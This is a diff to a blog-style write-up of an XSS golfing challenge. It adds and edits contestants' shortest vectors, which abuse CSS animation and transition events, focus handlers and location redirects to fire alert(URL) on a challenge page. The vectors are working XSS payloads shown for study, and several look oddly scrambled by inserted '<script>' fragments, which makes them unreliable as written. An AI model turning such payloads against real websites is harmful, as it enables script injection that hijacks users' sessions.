@@ -602,7 +602,14 @@ Here, we can see the payload injected in `index3.php`, triggering XSS via CSS an
 Masato's first vector worked on Edge. But it contained too much 0-day to show here :D His shortest submission targeted Chrome and uses CSS animations on `index3.php`. 
 
 ```html
-k/index2.php'o<script>nfocus=location=`index3/${all[58].src}%26xss='onanimationcut='alert(location)%26css=*{animation:a}@keyframes%2Ba{`+id=a+tabindex=0#a
+k/index2.php'o<script>nfocus=location=`index3/${all[60].src}%26xss='onanimationcut='alert(location)%26css=*{animation:a}@keyframes%2Ba{`+id=a+tabindex=0#a
+```
+## Oren Hafif, 146 bytes, Chrome, no user interaction
+
+Oren submitted the shortest animation-based vector, highly optimized, abusing a CSS parser quirk to save a byte. Thsi should be as short as it gets with animations.
+
+```html
+'tabindex=0+id=x+onfocus<script>='location=`index3/index2.php${all[60].src}%26xss=\x27onanimationcut=alert(URL)+%26css=p{animation:x}@keyframes+x{`#x
 ```
 
 ### Ben Hayak, 142 bytes, Chrome, no user interaction
@@ -610,7 +617,7 @@ k/index2.php'o<script>nfocus=location=`index3/${all[58].src}%26xss='onanimationc
 This is a true piece of beauty and took a long time to develop. Contrary to most other solutions, it uses CSS transitions instead of animations. No need to use the `&css` parameter!
 
 ```html
-'onfocus=location=`<script>index3/index2.php${all[58].src}%26xss='ontransitionunload='alert(URL)'`%2bURL+id=b+style=transition:1s+tabindex=0#b
+'onfocus=location=`<script>index3/index2.php${all[60].src}%26xss='ontransitionunload='alert(URL)'`%2bURL+id=b+style=transition:1s+tabindex=0#b
 ```
 
 ### phiber, 141 bytes, Chrome, no user interaction
@@ -618,7 +625,7 @@ This is a true piece of beauty and took a long time to develop. Contrary to most
 Now this is one of the first vectors that used aggressive optimization combined with CSS transitions. Turns out that transitions are shorter than animations - a valuable save of bytes.
 
 ```html
-'on<script>focus=location=[`index3/index2.php`,all[58].src,URL.replace(/\//g,`transition`)]+on/unload=alert(URL)+id=a+style=/:1s+tabindex=1#a
+'on<script>focus=location=[`index3/index2.php`,all[60].src,URL.replace(/\//g,`transition`)]+on/unload=alert(URL)+id=a+style=/:1s+tabindex=1#a
 ```
 
 ### Gábor Molnár, reached 136 bytes, Chrome, no user interaction
@@ -626,7 +633,7 @@ Now this is one of the first vectors that used aggressive optimization combined 
 And even more aggressive optimization exposed by this vector. Note, that this vector is only one byte away from the winning vector and almost looks the same. 
 
 ```html
-'on<script>focus=location=[`index3/index2.php`,all[58].src,URL.split`/`.join`transition`]+on//cut=alert(URL)+style=/:1+id=x+tabindex=0#x
+'on<script>focus=location=[`index3/index2.php`,all[60].src,URL.split`/`.join`transition`]+on//cut=alert(URL)+style=/:1+id=x+tabindex=0#x
 ```
 
 ### Pepe Vila, reached a 135 bytes, Chrome, no user interaction of course
@@ -634,7 +641,7 @@ And even more aggressive optimization exposed by this vector. Note, that this ve
 And this is the winner. 135 bytes, that, after the challenge ended were even shortened a bit more. Maybe Pepe will add a comment to this post and show that there was even more shortening potential :D
 
 ```html
-'style=transition:1s+id=x+onwebkittransitionend=oncut=`<script>`?alert(URL):location=[`index3/index2.php`,all[58].src,URL]+tabindex=1#x
+'style=transition:1s+id=x+onwebkittransitionend=oncut=`<script>`?alert(URL):location=[`index3/index2.php`,all[60].src,URL]+tabindex=1#x
 ```
 
 Lessons learned: 
@@ -653,7 +660,7 @@ Some of the submissions we received were so cool, that we decided to award speci
 Pepe tried to trick us into believing, that it's fine that the first alert pops on the `index.php` page - and the seconds one on `index3.php`.
 
 ```html
-'style=transition:1s+id=x+onwebkittransitionend=alert(URL)?oncut:location=`<script>index3/index2.php${all[56].src}${URL}`+tabindex=1#x
+'style=transition:1s+id=x+onwebkittransitionend=alert(URL)?oncut:location=`<script>index3/index2.php${all[60].src}${URL}`+tabindex=1#x
 ```
 For a second we agreed but then, after talking with other challengers, concluded that this is not according to the rules. So, we awarded a prize for creativity and moved on. Others had the dame idea later on - better luck next time :)
 
